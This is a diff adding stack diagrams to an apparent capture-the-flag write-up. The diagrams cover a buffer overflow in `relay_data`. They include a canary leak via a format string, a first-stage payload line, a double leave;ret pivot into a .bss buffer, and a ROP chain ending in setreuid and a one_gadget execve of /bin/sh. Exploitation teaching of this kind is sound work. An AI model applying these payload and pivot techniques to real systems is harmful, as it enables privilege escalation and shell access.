@@ -41,6 +41,21 @@ offset 40 : leaked canary (8)
 offset 48 : relay_buf address 0x404200  (→ saved rbp)
 offset 56 : leave;ret gadget address    (→ return address)
 ```
+
+### Stack diagram — frame of `relay_data` (the 64B read reaches 24B past the buffer)
+
+```
+ high addr ┌──────────────────────────────┐
+  off 56   │ return address       (8)      │ ◄── p64(leave;ret)   → starts the pivot
+  off 48   │ saved RBP            (8)      │ ◄── p64(relay_buf)   → becomes RSP after pivot
+  off 40   │ stack canary         (8)      │ ◄── p64(canary)      ← leaked via printf %17$p
+           ├──────────────────────────────┤
+  off 0    │ buf "RELAY:<len>"+pad  (40)   │ ◄── strncmp passes; strtoul reads <len>
+ low addr  └──────────────────────────────┘    read(…,0x40) ▲  (only the top 24B matter)
+
+first = b"RELAY:<len>".ljust(40,b"A") + p64(canary) + p64(relay_buf) + p64(leave_ret)
+```
+
 `relay_data` then parses `RELAY:<len>` and does `read(0, relay_buf, len)` — loading the **second input into the global buffer**, the actual ROP store.
 
 ---
@@ -56,6 +71,28 @@ offset 56 : leave;ret gadget address    (→ return address)
 ```
 second_stage = p64(0)  +  ROP chain     # dummy(→rbp) + execution starts at relay_buf+8
 ```
+
+### Diagram — double `leave;ret` pivot into `relay_buf` (.bss)
+
+The saved-RBP slot holds `&relay_buf` and the return slot holds a `leave;ret`, so the
+epilogue walks RSP out of the tiny 24B frame into the 512B global buffer, where the
+real chain was pre-loaded by the `read(0, relay_buf, len)` second input.
+
+```
+   relay_buf (.bss @ 0x404200)        ┌───────────────────────────┐ ◄── RSP after the pivot
+      +0x00 │ dummy  p64(0)            │ ◄── eaten by the 2nd leave's `pop rbp`
+      +0x08 │ setreuid(1025,1025)      │ ◄── ROP chain starts here
+      +...  │ pop rbx;0 / pop r12;0    │     (one_gadget constraints: rbx=0, r12=0)
+      +...  │ pop rbp; relay_buf+0x100 │     (rbp must be writable)
+      +...  │ one_gadget execve(/bin/sh)│
+            └───────────────────────────┘
+
+ 1st leave;ret :  pop rbp → rbp = &relay_buf ;  ret → 2nd leave;ret
+ 2nd leave;ret :  mov rsp,rbp → RSP = &relay_buf ;  pop rbp (dummy) ;  ret → relay_buf+8
+```
+
+`system()` can't run on this tiny `.bss` stack (`posix_spawn` underflows it), so the
+chain finishes with a `one_gadget` `execve` instead.
 
 ---
 
